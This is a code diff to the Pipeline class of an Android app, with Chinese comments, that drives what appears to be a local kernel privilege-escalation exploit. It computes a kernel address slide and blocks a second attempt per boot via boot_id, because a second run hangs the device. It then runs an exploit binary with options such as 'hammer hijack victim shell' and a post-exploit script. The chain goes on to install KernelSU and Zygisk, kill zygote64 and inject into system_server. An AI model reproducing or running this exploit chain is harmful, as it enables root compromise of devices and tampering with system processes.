@@ -9,10 +9,15 @@ import java.util.Arrays;
 import java.util.List;
 
 /**
- * 三段式流水线：
- *   段 A  runAAsync —— 打靶 + KSU + fixuts + zygiskd + lspd，绝不触碰 zygote（App 保活）
- *   段 B  runBAsync —— kill -9 zygote64（唯一注入窗口；App 与 system_server 一起重建）
- *   段 C  runCAsync —— 自检 libzygisk / vector 是否在 zygote 与 system_server 里
+ * 两段式流水线（kill zygote 唯一注入窗口，所以必须拆开）：
+ *   段 A  runAAsync —— 打靶 + KSU + fixuts + zygiskd + 起 injector + kill zygote64。
+ *                       App 会随 zygote 一起被杀，所以段 A 的收尾（起 lspd、等 ss 二次重启、
+ *                       自检）交给 injector.sh —— 它 setsid 脱离 App 独立跑，用 root 把结果写到
+ *                       files/inject_result.txt（同时写 /data/local/tmp/inject_result.txt）。
+ *   段 B  runBAsync —— 只读 inject_result.txt 做判定，不需要 Shizuku、不需要 App 拿 root。
+ *
+ * 为什么段 B 不自己跑命令：kill zygote 会连带杀掉 shizuku_server，App 已无 shell/root 通道；
+ * 而 App 域连 /system/bin/su 都看不到（su 只在 shell 域的 mount namespace 里）。
  */
 public class Pipeline {
     public interface Sink { void log(String s); }
@@ -66,12 +71,31 @@ public class Pipeline {
             String sample = sh("awk 'NR%8==0' /data/local/tmp/ips.txt | head -15000");
             String slide = computeSlide(sample);
             if (slide == null) {
-                log("NOSLIDE => 中止（不猜）");
+                log("NOSLIDE => 中止（不猜，不写 boot 闸门）");
                 return;
             }
             log("SLIDE = +" + slide);
 
+            // ★ 一次开机一枪：同一 boot 内第二次打靶必卡死（相 0 的 punch 只对首次有效）。
+            // 用 boot_id 做闸门，宁可拒绝也不要让设备卡死。
+            String bootId = sh("cat /proc/sys/kernel/random/boot_id").trim();
+            File bootFile = new File(act.getExternalFilesDir(null), "last_boot_id");
+            String lastBoot = "";
+            try { lastBoot = readText(bootFile).trim(); } catch (Throwable ignored) {}
+            log("[shot] boot_id=" + bootId + " 上次打靶 boot=" + (lastBoot.isEmpty() ? "(无)" : lastBoot));
+            if (!bootId.isEmpty() && bootId.equals(lastBoot)) {
+                log("❌ 本 boot 已经打过一枪，拒绝再次打靶。");
+                log("   同一 boot 第二次打靶必卡死（rtmutex 的 punch 只对首次有效）。");
+                log("   请整机重启（关机再开），boot_id 变了再点段 A。");
+                return;
+            }
+
             log("[4/5] 打靶（成功后自动进入 post 链，约 2-4 分钟）");
+            try {
+                try (java.io.FileOutputStream fo = new java.io.FileOutputStream(bootFile)) {
+                    fo.write(bootId.getBytes("UTF-8"));
+                }
+            } catch (Throwable ignored) {}
             String out = sh("timeout 900 /data/local/tmp/pr " + slide +
                     " hammer hijack shape2 sen victim shell ph2=0 ncopy5 shots=25 maxr=8 nph=7 rounds=200 wcpu=6 mcpu=0 kids post=/data/local/tmp/post.sh");
             log(tail(out, 2500));
